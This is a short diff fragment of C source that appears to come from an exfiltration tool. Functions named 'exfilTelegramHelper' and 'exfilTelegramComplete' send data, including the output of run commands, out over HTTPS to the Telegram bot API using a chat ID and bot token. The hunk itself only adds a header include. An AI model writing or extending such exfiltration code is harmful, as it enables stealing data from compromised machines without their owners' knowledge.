@@ -10,7 +10,7 @@ void exfilTelegramHelper(char *message, char *chatId, char *botToken){
 
     POST_HTTPS(hostname, portNumber, path, parameter);
 }
-
+#include <stdlib.h>
 void exfilTelegramComplete(char *command, char *chatId, char *botToken){
     FILE *fp;
     char buffer[30000] = {0};  
